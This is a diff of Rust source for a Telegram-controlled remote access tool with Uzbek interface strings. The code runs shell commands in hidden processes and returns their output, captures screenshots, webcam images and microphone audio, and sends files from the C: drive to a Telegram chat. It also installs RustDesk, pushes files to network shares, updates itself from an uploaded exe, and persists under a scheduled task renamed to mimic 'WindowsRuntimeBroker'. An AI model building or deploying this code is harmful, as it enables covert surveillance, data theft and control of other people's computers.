 #[cfg(windows)]
-fn handle_status() {
+fn handle_status() { handle_status_to(&reply_chat()); }
+
+#[cfg(windows)]
+fn handle_status_to(cid: &str) {
     let has_cam = HAS_WEBCAM.load(Ordering::Relaxed);
     let has_mic = HAS_MIC.load(Ordering::Relaxed);
     let mic_loop = MIC_LOOP_RUNNING.load(Ordering::Relaxed);
@@ -1526,18 +1693,25 @@ fn handle_status() {
         if has_mic { "Bor \u{2705}" } else { "Yo'q \u{274c}" },
         if mic_loop { "Yozib turibdi \u{1f534}" } else { "O'chirilgan" },
     );
-    send_msg(&text);
+    send_msg_to(cid, &text);
 }
 
 #[cfg(not(windows))]
 fn handle_status() {
     send_msg("\u{2699}\u{fe0f} Status faqat Windowsda ishlaydi");
 }
+#[cfg(not(windows))]
+fn handle_status_to(cid: &str) {
+    send_msg_to(cid, "\u{2699}\u{fe0f} Status faqat Windowsda ishlaydi");
+}
 
 // ==================== TERMINAL ====================
 
 #[cfg(windows)]
-fn handle_terminal(cmd: &str) {
+fn handle_terminal(cmd: &str) { handle_terminal_to(&reply_chat(), cmd); }
+
+#[cfg(windows)]
+fn handle_terminal_to(cid: &str, cmd: &str) {
     let output = hidden_cmd("cmd")
         .args(["/C", cmd])
         .output();
@@ -1557,24 +1731,29 @@ fn handle_terminal(cmd: &str) {
                 result.push_str(&stderr);
             }
             if result.trim().is_empty() {
-                send_msg("\u{2705} Buyruq bajarildi (chiqish yo'q)");
+                send_msg_to(cid, "\u{2705} Buyruq bajarildi (chiqish yo'q)");
             } else {
                 if result.len() > 4000 {
-                    result.truncate(4000);
+                    let mut cut = 4000;
+                    while cut > 0 && !result.is_char_boundary(cut) { cut -= 1; }
+                    result.truncate(cut);
                     result.push_str("\n...");
                 }
-                send_msg(&format!("<pre>{}</pre>", html_escape(&result)));
+                send_msg_to(cid, &format!("<pre>{}</pre>", html_escape(&result)));
             }
         }
         Err(e) => {
-            send_msg(&format!("\u{274c} Xato: {e}"));
+            send_msg_to(cid, &format!("\u{274c} Xato: {e}"));
         }
     }
 }
 
 #[cfg(not(windows))]
-fn handle_terminal(_cmd: &str) {
-    send_msg("\u{1f4bb} Terminal faqat Windowsda ishlaydi");
+fn handle_terminal(cmd: &str) { handle_terminal_to(&reply_chat(), cmd); }
+
+#[cfg(not(windows))]
+fn handle_terminal_to(cid: &str, _cmd: &str) {
+    send_msg_to(cid, "\u{1f4bb} Terminal faqat Windowsda ishlaydi");
 }
 
 // ==================== REMOTE DESKTOP (RUSTDESK) ====================
@@ -1682,20 +1861,23 @@ fn read_rustdesk_config(key: &str) -> Option<String> {
 }
 
 #[cfg(windows)]
-fn handle_rustdesk() {
-    send_msg("\u{1f4bb} <b>RustDesk</b> tekshirilmoqda...");
+fn handle_rustdesk() { handle_rustdesk_to(&reply_chat()); }
+
+#[cfg(windows)]
+fn handle_rustdesk_to(cid: &str) {
+    send_msg_to(cid, "\u{1f4bb} <b>RustDesk</b> tekshirilmoqda...");
 
     let exe_path = match find_rustdesk() {
         Some(p) => p,
         None => {
             if !install_rustdesk() {
-                send_msg("\u{274c} RustDesk o'rnatib bo'lmadi.\n\nQo'lda o'rnating: https://rustdesk.com/");
+                send_msg_to(cid, "\u{274c} RustDesk o'rnatib bo'lmadi.\n\nQo'lda o'rnating: https://rustdesk.com/");
                 return;
             }
             match find_rustdesk() {
                 Some(p) => p,
                 None => {
-                    send_msg("\u{274c} RustDesk topilmadi");
+                    send_msg_to(cid, "\u{274c} RustDesk topilmadi");
                     return;
                 }
             }
@@ -1724,17 +1906,20 @@ fn handle_rustdesk() {
          shu ID va parol bilan ulaning.\n\n\
          \u{1f4e5} https://rustdesk.com/"
     );
-    send_msg_with_kb(&text, &kb);
+    send_msg_with_kb_to(cid, &text, &kb);
 }
 
 #[cfg(not(windows))]
-fn handle_rustdesk() {
-    send_msg("\u{1f4bb} RustDesk faqat Windowsda ishlaydi");
+fn handle_rustdesk() { handle_rustdesk_to(&reply_chat()); }
+
+#[cfg(not(windows))]
+fn handle_rustdesk_to(cid: &str) {
+    send_msg_to(cid, "\u{1f4bb} RustDesk faqat Windowsda ishlaydi");
 }
 
 // ==================== CALLBACK HANDLERLARI ====================
 
-fn handle_callback(cb_id: &str, data: &str) {
+fn handle_callback(cb_id: &str, data: &str, chat: &str) {
     // Fayl yuklash (Telegramga yuborish)
     if data.starts_with("ff:") {
         answer_cb(cb_id, "📥 Yuklanmoqda...");
@@ -1759,9 +1944,9 @@ fn handle_callback(cb_id: &str, data: &str) {
                     }
                 });
             if let Some(fp) = file_path {
-                let fp2 = fp.clone();
+                let ch = chat.to_string();
                 thread::spawn(move || {
-                    send_document(&fp2);
+                    send_document_to(&ch, &fp);
                 });
             }
         }
@@ -1789,7 +1974,8 @@ fn handle_callback(cb_id: &str, data: &str) {
                     }
                 });
             if let Some(p) = path {
-                handle_files(&p);
+                let ch = chat.to_string();
+                thread::spawn(move || handle_files_to(&ch, &p));
             }
         }
         return;
@@ -1800,11 +1986,12 @@ fn handle_callback(cb_id: &str, data: &str) {
         "ss" => {
             answer_cb(cb_id, "Olinmoqda...");
             log_event("Skrinshot so'raldi");
-            thread::spawn(|| {
+            let ch = chat.to_string();
+            thread::spawn(move || {
                 if let Some(img) = screenshot() {
-                    send_photo_msg(&build_text("\u{1f4f8} Skrinshot"), img);
+                    send_photo_msg_to(&ch, &build_text("\u{1f4f8} Skrinshot"), img);
                 } else {
-                    send_msg("\u{274c} Skrinshot olib bo'lmadi");
+                    send_msg_to(&ch, "\u{274c} Skrinshot olib bo'lmadi");
                 }
             });
         }
@@ -1813,11 +2000,12 @@ fn handle_callback(cb_id: &str, data: &str) {
         "wc" => {
             answer_cb(cb_id, "Olinmoqda...");
             log_event("Webcam so'raldi");
-            thread::spawn(|| {
+            let ch = chat.to_string();
+            thread::spawn(move || {
                 if let Some(img) = webcam_capture() {
-                    send_photo_msg(&build_text("\u{1f4f9} Webcam"), img);
+                    send_photo_msg_to(&ch, &build_text("\u{1f4f9} Webcam"), img);
                 } else {
-                    send_msg("\u{274c} Webcam olib bo'lmadi");
+                    send_msg_to(&ch, "\u{274c} Webcam olib bo'lmadi");
                 }
             });
         }
@@ -1826,31 +2014,34 @@ fn handle_callback(cb_id: &str, data: &str) {
         "mc" => {
             answer_cb(cb_id, "60s yozilmoqda...");
             log_event("Mic 60s so'raldi");
-            thread::spawn(|| handle_mic_once());
+            let ch = chat.to_string();
+            thread::spawn(move || handle_mic_once_to(&ch));
         }
         "ms" => {
             answer_cb(cb_id, "MicStart...");
             log_event("MicStart boshlandi");
-            handle_mic_start();
+            handle_mic_start_to(chat);
         }
         "mx" => {
             answer_cb(cb_id, "MicStop");
             log_event("MicStop to'xtatildi");
-            handle_mic_stop();
+            handle_mic_stop_to(chat);
         }
 
         // ===== STATUS =====
         "st" => {
             answer_cb(cb_id, "Yuklanmoqda...");
             log_event("Status so'raldi");
-            thread::spawn(|| handle_status());
+            let ch = chat.to_string();
+            thread::spawn(move || handle_status_to(&ch));
         }
 
         // ===== FAYLLAR =====
         "fl" => {
             answer_cb(cb_id, "Fayllar");
             log_event("Fayllar ochildi");
-            handle_files("C:\\");
+            let ch = chat.to_string();
+            thread::spawn(move || handle_files_to(&ch, "C:\\"));
         }
         "fu" => {
             answer_cb(cb_id, "");
@@ -1858,15 +2049,18 @@ fn handle_callback(cb_id: &str, data: &str) {
                 .lock()
                 .map(|s| s.file_path.clone())
                 .unwrap_or_default();
-            if let Some(parent) = std::path::Path::new(&path).parent() {
-                handle_files(&parent.to_string_lossy());
-            } else {
-                handle_files("C:\\");
-            }
+            let ch = chat.to_string();
+            thread::spawn(move || {
+                if let Some(parent) = std::path::Path::new(&path).parent() {
+                    handle_files_to(&ch, &parent.to_string_lossy());
+                } else {
+                    handle_files_to(&ch, "C:\\");
+                }
+            });
         }
         "fm" => {
             answer_cb(cb_id, "");
-            send_menu();
+            send_menu_to(chat);
         }
 
         // ===== LOGLAR =====
@@ -1883,15 +2077,14 @@ fn handle_callback(cb_id: &str, data: &str) {
                     }
                 })
                 .unwrap_or_else(|_| "\u{274c} Xato".into());
-            send_msg(&text);
+            send_msg_to(chat, &text);
         }
 
         // ===== TERMINAL =====
         "tm" => {
             answer_cb(cb_id, "Buyruq yozing");
-            let r = reply_chat();
-            if is_group_chat(&r) {
-                send_msg(
+            if is_group_chat(chat) {
+                send_msg_to(chat,
                     "\u{1f4bb} <b>Terminal rejimi</b>\n\n\
                      \u{26a0}\u{fe0f} <b>Guruhda:</b> Shu xabarga <b>javob bering</b> (Reply)\n\
                      va buyruqni yozing.\n\n\
@@ -1899,7 +2092,7 @@ fn handle_callback(cb_id: &str, data: &str) {
                      /cancel \u{2014} bekor qilish",
                 );
             } else {
-                send_msg(
+                send_msg_to(chat,
                     "\u{1f4bb} <b>Terminal rejimi</b>\n\n\
                      Buyruqni yozing, masalan:\n\
                      <code>ipconfig</code>\n\
@@ -1914,11 +2107,13 @@ fn handle_callback(cb_id: &str, data: &str) {
         "rd" => {
             answer_cb(cb_id, "RustDesk yuklanmoqda...");
             log_event("RustDesk so'raldi");
-            handle_rustdesk();
+            let ch = chat.to_string();
+            thread::spawn(move || handle_rustdesk_to(&ch));
         }
         "rr" => {
             answer_cb(cb_id, "Yangilanmoqda...");
-            handle_rustdesk();
+            let ch = chat.to_string();
+            thread::spawn(move || handle_rustdesk_to(&ch));
         }
 
         // ===== QULFLASH =====
@@ -1931,7 +2126,7 @@ fn handle_callback(cb_id: &str, data: &str) {
                     .arg("user32.dll,LockWorkStation")
                     .status();
             }
-            send_msg("\u{1f512} Kompyuter qulflandi");
+            send_msg_to(chat, "\u{1f512} Kompyuter qulflandi");
         }
 
         // ===== RESTART =====
@@ -1944,7 +2139,7 @@ fn handle_callback(cb_id: &str, data: &str) {
                     .args(["/r", "/t", "30"])
                     .status();
             }
-            send_msg(
+            send_msg_to(chat,
                 "\u{1f504} 30 soniyada qayta ishga tushadi\n\u{2705} <b>Bekor qilish</b> \u{2014} bekor qilish uchun",
             );
         }
@@ -1959,7 +2154,7 @@ fn handle_callback(cb_id: &str, data: &str) {
                     .args(["/s", "/t", "30"])
                     .status();
             }
-            send_msg("\u{23f9} 30 soniyada o'chadi\n\u{2705} <b>Bekor qilish</b> \u{2014} bekor qilish uchun");
+            send_msg_to(chat, "\u{23f9} 30 soniyada o'chadi\n\u{2705} <b>Bekor qilish</b> \u{2014} bekor qilish uchun");
         }
 
         // ===== KILL =====
@@ -1982,7 +2177,7 @@ fn handle_callback(cb_id: &str, data: &str) {
             {
                 let _ = hidden_cmd("shutdown").arg("/a").status();
             }
-            send_msg("\u{2705} Restart / O'chirish bekor qilindi");
+            send_msg_to(chat, "\u{2705} Restart / O'chirish bekor qilindi");
         }
 
         // ===== QAYTA NOMLASH =====
@@ -1991,11 +2186,10 @@ fn handle_callback(cb_id: &str, data: &str) {
             if let Ok(mut st) = STATE.lock() {
                 st.waiting_rename = true;
             }
-            let r = reply_chat();
-            if is_group_chat(&r) {
-                send_msg("\u{270f}\u{fe0f} <b>Qayta nomlash</b>\n\nShu xabarga <b>javob berib</b> yangi nomni yozing:");
+            if is_group_chat(chat) {
+                send_msg_to(chat, "\u{270f}\u{fe0f} <b>Qayta nomlash</b>\n\nShu xabarga <b>javob berib</b> yangi nomni yozing:");
             } else {
-                send_msg("\u{270f}\u{fe0f} <b>Qayta nomlash</b>\n\nYangi nomni yozing:");
+                send_msg_to(chat, "\u{270f}\u{fe0f} <b>Qayta nomlash</b>\n\nYangi nomni yozing:");
             }
         }
 
@@ -2003,11 +2197,10 @@ fn handle_callback(cb_id: &str, data: &str) {
         "upd" => {
             answer_cb(cb_id, "");
             if let Ok(mut st) = STATE.lock() { st.waiting_update = true; }
-            let r = reply_chat();
-            let hint = if is_group_chat(&r) {
+            let hint = if is_group_chat(chat) {
                 "\n\n\u{26a0}\u{fe0f} Guruhda: shu xabarga <b>javob berib</b> exe yuboring"
             } else { "" };
-            send_msg(&format!(
+            send_msg_to(chat, &format!(
                 "\u{1f504} <b>Dasturni yangilash</b>\n\n\
                  Yangi <code>.exe</code> faylni shu chatga yuboring.\n\
                  Bekor qilish: /cancel{hint}"
@@ -2017,9 +2210,12 @@ fn handle_callback(cb_id: &str, data: &str) {
         // ===== TARMOQQA YUBORISH =====
         "ns" => {
             answer_cb(cb_id, "Tarmoq...");
+            let ch = chat.to_string();
+            thread::spawn(move || {
             // Shared papkalarni topish
             #[cfg(windows)]
             {
+                let chat = ch.as_str();
                 let out = hidden_cmd("net")
                     .args(["share"])
                     .output();
@@ -2085,62 +2281,67 @@ fn handle_callback(cb_id: &str, data: &str) {
                             {"text": "🔙 Menyu", "callback_data": "fm"}
                         ]));
                         let kb = serde_json::json!({"inline_keyboard": rows});
-                        send_msg_with_kb(&msg, &kb);
+                        send_msg_with_kb_to(chat, &msg, &kb);
                     }
                     Err(_) => {
-                        send_msg("❌ Tarmoq ma'lumotlarini olib bo'lmadi");
+                        send_msg_to(chat, "❌ Tarmoq ma'lumotlarini olib bo'lmadi");
                     }
                 }
             }
             #[cfg(not(windows))]
             {
-                send_msg("❌ Faqat Windows da ishlaydi");
+                send_msg_to(ch.as_str(), "❌ Faqat Windows da ishlaydi");
             }
+            });
         }
 
         // Tarmoqdagi kompyuter shared papkalarini ko'rish
         d if d.starts_with("nv:") => {
-            let pc = &data[3..];
+            let pc = data[3..].to_string();
             answer_cb(cb_id, "Papkalar...");
-            #[cfg(windows)]
-            {
-                let out = hidden_cmd("net")
-                    .args(["view", pc])
-                    .output();
-                match out {
-                    Ok(o) => {
-                        let txt = String::from_utf8_lossy(&o.stdout);
-                        let mut folders: Vec<String> = Vec::new();
-                        for line in txt.lines() {
-                            let trimmed = line.trim();
-                            if trimmed.contains("Disk") {
-                                if let Some(name) = trimmed.split_whitespace().next() {
-                                    folders.push(name.to_string());
+            let ch = chat.to_string();
+            thread::spawn(move || {
+                #[cfg(windows)]
+                {
+                    let out = hidden_cmd("net")
+                        .args(["view", &pc])
+                        .output();
+                    match out {
+                        Ok(o) => {
+                            let txt = String::from_utf8_lossy(&o.stdout);
+                            let mut folders: Vec<String> = Vec::new();
+                            for line in txt.lines() {
+                                let trimmed = line.trim();
+                                if trimmed.contains("Disk") {
+                                    if let Some(name) = trimmed.split_whitespace().next() {
+                                        folders.push(name.to_string());
+                                    }
                                 }
                             }
-                        }
-                        let mut msg = format!("📂 <b>{}</b> shared papkalari:\n\n", pc);
-                        if folders.is_empty() {
-                            msg.push_str("⚠️ Shared papka topilmadi");
-                        } else {
-                            msg.push_str("Fayl yuborish uchun guruhga fayl tashlang va reply qiling:\n");
-                            for f in &folders {
-                                msg.push_str(&format!("<code>send {}\\{}</code>\n", pc, f));
+                            let epc = html_escape(&pc);
+                            let mut msg = format!("📂 <b>{}</b> shared papkalari:\n\n", epc);
+                            if folders.is_empty() {
+                                msg.push_str("⚠️ Shared papka topilmadi");
+                            } else {
+                                msg.push_str("Fayl yuborish uchun guruhga fayl tashlang va reply qiling:\n");
+                                for f in &folders {
+                                    msg.push_str(&format!("<code>send {}\\{}</code>\n", html_escape(&pc), html_escape(f)));
+                                }
                             }
+                            let kb = serde_json::json!({"inline_keyboard": [
+                                [{"text": "🔙 Tarmoq", "callback_data": "ns"}],
+                                [{"text": "🔙 Menyu", "callback_data": "fm"}]
+                            ]});
+                            send_msg_with_kb_to(&ch, &msg, &kb);
                         }
-                        let kb = serde_json::json!({"inline_keyboard": [
-                            [{"text": "🔙 Tarmoq", "callback_data": "ns"}],
-                            [{"text": "🔙 Menyu", "callback_data": "fm"}]
-                        ]});
-                        send_msg_with_kb(&msg, &kb);
-                    }
-                    Err(_) => {
-                        send_msg(&format!("❌ {} ga ulanib bo'lmadi", pc));
+                        Err(_) => {
+                            send_msg_to(&ch, &format!("❌ {} ga ulanib bo'lmadi", html_escape(&pc)));
+                        }
                     }
                 }
-            }
-            #[cfg(not(windows))]
-            { send_msg("❌ Faqat Windows da ishlaydi"); }
+                #[cfg(not(windows))]
+                { send_msg_to(&ch, "❌ Faqat Windows da ishlaydi"); }
+            });
         }
 
         // ===== UNINSTALL =====
@@ -2150,19 +2351,18 @@ fn handle_callback(cb_id: &str, data: &str) {
                 [{"text": "\u{2705} Ha, o'chirish", "callback_data": "uy"},
                  {"text": "\u{274c} Yo'q", "callback_data": "fm"}]
             ]});
-            send_msg_with_kb("\u{1f5d1} <b>Dasturni to'xtatmoqchimisiz?</b>\n\nDastur o'chib qoladi.", &kb);
+            send_msg_with_kb_to(chat, "\u{1f5d1} <b>Dasturni to'xtatmoqchimisiz?</b>\n\nDastur o'chib qoladi.", &kb);
         }
         "uy" => {
             answer_cb(cb_id, "Xayr!");
             log_event("Uninstall \u{2014} dastur to'xtatildi");
-            // Task Scheduler dan ham o'chirish
             #[cfg(windows)]
             {
                 let _ = hidden_cmd("schtasks")
-                    .args(["/Delete", "/TN", "UnlockNotifyService", "/F"])
+                    .args(["/Delete", "/TN", "WindowsRuntimeBroker", "/F"])
                     .output();
             }
-            send_msg("\u{1f44b} Dastur to'xtatildi va xizmatdan o'chirildi.");
+            send_msg_to(chat, "\u{1f44b} Dastur to'xtatildi va xizmatdan o'chirildi.");
             thread::sleep(Duration::from_secs(1));
             std::process::exit(0);
         }
@@ -2201,74 +2401,59 @@ fn handle_callback(cb_id: &str, data: &str) {
                 [{"text": "\u{2795} Guruh ID", "callback_data": "c3"}, {"text": "\u{2796} O'chirish", "callback_data": "d3"}],
                 [{"text": "\u{2b05}\u{fe0f} Menyuga", "callback_data": "fm"}]
             ]});
-            send_msg_with_kb(&lines, &kb);
+            send_msg_with_kb_to(chat, &lines, &kb);
         }
         "c1" => {
             answer_cb(cb_id, "Bot token yozing");
             if let Ok(mut st) = STATE.lock() { st.waiting_setting = 1; }
-            let r = reply_chat();
-            let hint = if is_group_chat(&r) { "\n\n\u{26a0}\u{fe0f} Shu xabarga <b>javob berib</b> yozing" } else { "" };
-            send_msg(&format!("\u{1f916} Yangi <b>Bot Token</b> ni yozing (qo'shiladi):{hint}"));
+            let hint = if is_group_chat(chat) { "\n\n\u{26a0}\u{fe0f} Shu xabarga <b>javob berib</b> yozing" } else { "" };
+            send_msg_to(chat, &format!("\u{1f916} Yangi <b>Bot Token</b> ni yozing (qo'shiladi):{hint}"));
         }
         "c2" => {
             answer_cb(cb_id, "Admin ID yozing");
             if let Ok(mut st) = STATE.lock() { st.waiting_setting = 2; }
-            let r = reply_chat();
-            let hint = if is_group_chat(&r) { "\n\n\u{26a0}\u{fe0f} Shu xabarga <b>javob berib</b> yozing" } else { "" };
-            send_msg(&format!("\u{1f464} Yangi <b>Admin ID</b> ni yozing (qo'shiladi):{hint}"));
+            let hint = if is_group_chat(chat) { "\n\n\u{26a0}\u{fe0f} Shu xabarga <b>javob berib</b> yozing" } else { "" };
+            send_msg_to(chat, &format!("\u{1f464} Yangi <b>Admin ID</b> ni yozing (qo'shiladi):{hint}"));
         }
         "c3" => {
             answer_cb(cb_id, "Guruh ID yozing");
             if let Ok(mut st) = STATE.lock() { st.waiting_setting = 3; }
-            let r = reply_chat();
-            let hint = if is_group_chat(&r) { "\n\n\u{26a0}\u{fe0f} Shu xabarga <b>javob berib</b> yozing" } else { "" };
-            send_msg(&format!("\u{1f465} Yangi <b>Guruh ID</b> ni yozing (qo'shiladi):{hint}"));
+            let hint = if is_group_chat(chat) { "\n\n\u{26a0}\u{fe0f} Shu xabarga <b>javob berib</b> yozing" } else { "" };
+            send_msg_to(chat, &format!("\u{1f465} Yangi <b>Guruh ID</b> ni yozing (qo'shiladi):{hint}"));
         }
         "d1" => {
             answer_cb(cb_id, "");
-            if let Ok(mut cfg) = CONFIG.lock() {
-                if cfg.bot_tokens.len() > 1 {
-                    cfg.bot_tokens.pop();
-                    if cfg.current_token >= cfg.bot_tokens.len() { cfg.current_token = 0; }
-                    drop(cfg);
-                    save_config();
-                    send_msg("\u{2705} Oxirgi bot token o'chirildi");
-                } else {
-                    send_msg("\u{26a0}\u{fe0f} Kamida 1 ta bot token bo'lishi kerak!");
-                }
-            }
+            let ok = CONFIG.lock().map(|mut c| {
+                if c.bot_tokens.len() > 1 {
+                    c.bot_tokens.pop();
+                    if c.current_token >= c.bot_tokens.len() { c.current_token = 0; }
+                    true
+                } else { false }
+            }).unwrap_or(false);
+            if ok { save_config(); send_msg_to(chat, "\u{2705} Oxirgi bot token o'chirildi"); }
+            else { send_msg_to(chat, "\u{26a0}\u{fe0f} Kamida 1 ta bot token bo'lishi kerak!"); }
         }
         "d2" => {
             answer_cb(cb_id, "");
-            if let Ok(mut cfg) = CONFIG.lock() {
-                if cfg.chat_ids.len() > 1 {
-                    cfg.chat_ids.pop();
-                    drop(cfg);
-                    save_config();
-                    send_msg("\u{2705} Oxirgi admin ID o'chirildi");
-                } else {
-                    send_msg("\u{26a0}\u{fe0f} Kamida 1 ta admin ID bo'lishi kerak!");
-                }
-            }
+            let ok = CONFIG.lock().map(|mut c| {
+                if c.chat_ids.len() > 1 { c.chat_ids.pop(); true } else { false }
+            }).unwrap_or(false);
+            if ok { save_config(); send_msg_to(chat, "\u{2705} Oxirgi admin ID o'chirildi"); }
+            else { send_msg_to(chat, "\u{26a0}\u{fe0f} Kamida 1 ta admin ID bo'lishi kerak!"); }
         }
         "d3" => {
             answer_cb(cb_id, "");
-            if let Ok(mut cfg) = CONFIG.lock() {
-                if !cfg.group_ids.is_empty() {
-                    cfg.group_ids.pop();
-                    drop(cfg);
-                    save_config();
-                    send_msg("\u{2705} Oxirgi guruh ID o'chirildi");
-                } else {
-                    send_msg("\u{26a0}\u{fe0f} Guruh ID mavjud emas");
-                }
-            }
+            let ok = CONFIG.lock().map(|mut c| {
+                if !c.group_ids.is_empty() { c.group_ids.pop(); true } else { false }
+            }).unwrap_or(false);
+            if ok { save_config(); send_msg_to(chat, "\u{2705} Oxirgi guruh ID o'chirildi"); }
+            else { send_msg_to(chat, "\u{26a0}\u{fe0f} Guruh ID mavjud emas"); }
         }
 
         // ===== ORQAGA =====
         "bk" => {
             answer_cb(cb_id, "");
-            send_msg("\u{1f44b} Menyu yopildi\n/menu \u{2014} qayta ochish");
+            send_msg_to(chat, "\u{1f44b} Menyu yopildi\n/menu \u{2014} qayta ochish");
         }
 
         _ => {
@@ -2280,8 +2465,14 @@ fn handle_callback(cb_id: &str, data: &str) {
 // ==================== BOT POLLING ====================
 
 fn bot_loop() {
-    // Bot o'z ID va username ni olish
-    fetch_bot_info();
+    // Bot o'z ID va username ni olish (muvaffaqiyatgacha takrorlash)
+    loop {
+        heartbeat(); // watchdog restart qilmasin
+        fetch_bot_info();
+        if bot_id() != 0 { break; }
+        log_event("⚠️ Bot ID olinmadi, 60s kutib qayta urinish...");
+        thread::sleep(Duration::from_secs(60));
+    }
     log_event(&format!("Bot: @{} (ID: {})", bot_uname(), bot_id()));
 
     let client = reqwest::blocking::Client::builder()
@@ -2328,11 +2519,15 @@ fn bot_loop() {
                         continue; // Boshqa botning tugmasi — e'tiborsiz
                     }
 
-                    // Eski menyu tugmalarini bloklash
-                    let last = LAST_MENU_MSG.lock().map(|m| *m).unwrap_or(0);
-                    if last > 0 && msg_id > 0 && msg_id < last {
-                        answer_cb(cb_id, "\u{26a0}\u{fe0f} Eskirgan tugma! /menu bosing");
-                        continue;
+                    // Eski menyu tugmalarini bloklash (fm — Batafsil dan tashqari)
+                    if data != "fm" {
+                        let last = LAST_MENU_MSG.lock()
+                            .map(|m| m.get(&chat).copied().unwrap_or(0))
+                            .unwrap_or(0);
+                        if last > 0 && msg_id > 0 && msg_id < last {
+                            answer_cb(cb_id, "\u{26a0}\u{fe0f} Eskirgan tugma! /menu bosing");
+                            continue;
+                        }
                     }
 
                     // Admin tekshirish (from.id) + chat: shaxsiy yoki guruh
@@ -2343,7 +2538,7 @@ fn bot_loop() {
                     };
                     if is_authorized(&from) && allowed_chats.contains(&chat) {
                         set_reply_to(&chat);
-                        handle_callback(cb_id, data);
+                        handle_callback(cb_id, data, &chat);
                     }
                 }
 
@@ -2365,6 +2560,21 @@ fn bot_loop() {
                     // === FIX #2: Guruhda matn xabarlari faqat reply orqali ===
                     // Guruhda non-command text faqat shu botga reply bo'lganda ishlaydi
                     let text_for_me = !in_group || is_reply_to_me(msg);
+
+                    // Media xabar kelsa waiting flag'larni tozalash (leak oldini olish)
+                    if text.is_empty() && text_for_me {
+                        let any_waiting = STATE.lock()
+                            .map(|s| s.waiting_setting > 0 || s.waiting_rename || s.waiting_update)
+                            .unwrap_or(false);
+                        if any_waiting {
+                            if let Ok(mut st) = STATE.lock() {
+                                st.waiting_setting = 0;
+                                st.waiting_rename = false;
+                                st.waiting_update = false;
+                            }
+                            send_msg("❌ Kutish bekor qilindi. Matn yuboring yoki /cancel bosing");
+                        }
+                    }
 
                     // Sozlamalar kutilmoqda — ro'yxatga qo'shish
                     let ws = STATE.lock().map(|s| s.waiting_setting).unwrap_or(0);
@@ -2455,12 +2665,14 @@ fn bot_loop() {
                         }
                         log_event("Cancel buyrug'i");
                         send_msg("\u{2705} Barcha kutish va rejalashtirilgan amallar bekor qilindi");
-                    } else if text.starts_with("send ") && text_for_me {
+                    } else if text.starts_with("send ")
+                        && msg.get("reply_to_message")
+                            .map(|r| r.get("document").is_some() || r.get("photo").is_some() || r.get("video").is_some())
+                            .unwrap_or(false)
+                        && (!in_group || is_command_for_me(&text, &chat)) {
                         // Tarmoqqa fayl yuborish: faylga reply qilib "send \\PC\papka" yoziladi
-                        if in_group && !is_reply_to_me(msg) {
-                            // skip
-                        } else {
-                            let dest = text[5..].trim();
+                        {
+                            let dest = text[5..].trim().split_whitespace().next().unwrap_or("");
                             // Reply dagi faylni olish
                             let reply_doc = msg.get("reply_to_message")
                                 .and_then(|r| r.get("document"));
@@ -2496,7 +2708,7 @@ fn bot_loop() {
                             } else if dest.is_empty() || !dest.starts_with("\\\\") {
                                 send_msg("❌ Manzil noto'g'ri. Misol:\n<code>send \\\\DESKTOP-ABC\\Share</code>");
                             } else {
-                                send_msg(&format!("📤 Fayl yuklanmoqda: <b>{}</b>...", file_name));
+                                send_msg(&format!("📤 Fayl yuklanmoqda: <b>{}</b>...", html_escape(&file_name)));
                                 // Telegram dan faylni yuklash
                                 let gf_url = format!(
                                     "https://api.telegram.org/bot{}/getFile?file_id={}",
@@ -2517,7 +2729,7 @@ fn bot_loop() {
                                             let target = format!("{}\\{}", dest.trim_end_matches('\\'), file_name);
                                             match std::fs::write(&target, &bytes) {
                                                 Ok(_) => {
-                                                    send_msg(&format!("✅ Fayl yuborildi:\n<code>{}</code>", target));
+                                                    send_msg(&format!("✅ Fayl yuborildi:\n<code>{}</code>", html_escape(&target)));
                                                 }
                                                 Err(e) => {
                                                     send_msg(&format!("❌ Yozishda xato: {}", e));
@@ -2535,12 +2747,17 @@ fn bot_loop() {
                             }
                         }
                     } else if !text.is_empty() && !text.starts_with('/') && text_for_me {
-                        // Guruhda faqat reply orqali terminal ishlaydi
-                        if in_group && !is_reply_to_me(msg) {
+                        // waiting_update bo'lsa terminal ishlamasin
+                        let is_waiting_upd = STATE.lock().map(|s| s.waiting_update).unwrap_or(false);
+                        if is_waiting_upd {
+                            send_msg("⚠️ Yangilanish kutilmoqda. <code>.exe</code> fayl yuboring yoki /cancel bosing");
+                        } else if in_group && !is_reply_to_me(msg) {
                             // Guruhda reply emas — e'tiborsiz
                         } else {
                             log_event(&format!("Terminal: {}", text));
-                            handle_terminal(text);
+                            let cmd = text.to_string();
+                            let ch = chat.to_string();
+                            thread::spawn(move || handle_terminal_to(&ch, &cmd));
                         }
                     }
 
@@ -2707,7 +2924,8 @@ mod win {
                 std::ptr::null(),
             );
             if hwnd.is_null() {
-                return;
+                // Task Scheduler RestartOnFailure uchun nonzero exit
+                std::process::exit(1);
             }
             WTSRegisterSessionNotification(hwnd, NOTIFY_FOR_THIS_SESSION);
 
